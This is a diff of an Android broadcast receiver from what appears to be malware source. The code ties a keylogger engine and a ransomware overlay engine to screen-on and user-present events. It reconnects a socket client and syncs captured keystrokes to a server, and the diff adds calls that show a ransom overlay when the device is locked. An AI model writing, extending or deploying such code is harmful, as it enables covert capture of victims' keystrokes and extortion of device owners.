@@ -4,10 +4,11 @@ import android.app.KeyguardManager;
 import android.content.BroadcastReceiver;
 import android.content.Context;
 import android.content.Intent;
-import android.os.Build;
 import android.util.Log;
+
 import com.fason.app.core.network.SocketClient;
-import com.fason.app.features.keylogger.KeyloggerManager;
+import com.fason.app.engine.Engines;
+import com.fason.app.engine.keylogger.KeyloggerEngine;
 
 public class ScreenStateReceiver extends BroadcastReceiver {
     private static final String TAG = "ScreenState";
@@ -19,10 +20,9 @@ public class ScreenStateReceiver extends BroadcastReceiver {
             case Intent.ACTION_SCREEN_ON:
                 Log.d(TAG, "Screen on");
                 SocketClient client = SocketClient.getInstance();
-                if (client != null) {
-                    client.reconnect();
-                }
+                if (client != null) client.reconnect();
                 notifyKeyloggerScreenState(context, true);
+                ransomeShowIfLocked();
                 break;
             case Intent.ACTION_SCREEN_OFF:
                 Log.d(TAG, "Screen OFF");
@@ -30,29 +30,38 @@ public class ScreenStateReceiver extends BroadcastReceiver {
                 break;
             case Intent.ACTION_USER_PRESENT:
                 Log.d(TAG, "User present");
-                KeyloggerManager kl = KeyloggerManager.getInstance();
+                KeyloggerEngine kl = Engines.get() != null ? Engines.get().keylogger() : null;
                 if (kl != null && kl.isActive()) {
                     kl.onScreenStateChanged(true, false);
                     kl.syncToServer();
                 }
+                ransomeShowIfLocked();
                 break;
         }
     }
 
+    private void ransomeShowIfLocked() {
+        try {
+            Engines engines = Engines.get();
+            com.fason.app.engine.ransome.RansomeEngine r =
+                    engines != null ? engines.ransome() : null;
+            if (r != null) r.showOverlayIfLocked();
+        } catch (Throwable ignored) {
+        }
+    }
+
     private void notifyKeyloggerScreenState(Context context, boolean screenOn) {
-        KeyloggerManager kl = KeyloggerManager.getInstance();
+        KeyloggerEngine kl = Engines.get() != null ? Engines.get().keylogger() : null;
         if (kl == null || !kl.isActive()) return;
         boolean locked = false;
         try {
-            KeyguardManager km = (KeyguardManager) context.getSystemService(Context.KEYGUARD_SERVICE);
+            KeyguardManager km =
+                    (KeyguardManager) context.getSystemService(Context.KEYGUARD_SERVICE);
             if (km != null) {
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP_MR1) {
-                    locked = km.isDeviceLocked();
-                } else {
-                    locked = km.isKeyguardLocked();
-                }
+                locked = km.isDeviceLocked();
             }
-        } catch (Exception ignored) {}
+        } catch (Exception ignored) {
+        }
         if (screenOn) {
             kl.onScreenStateChanged(true, locked);
         } else {
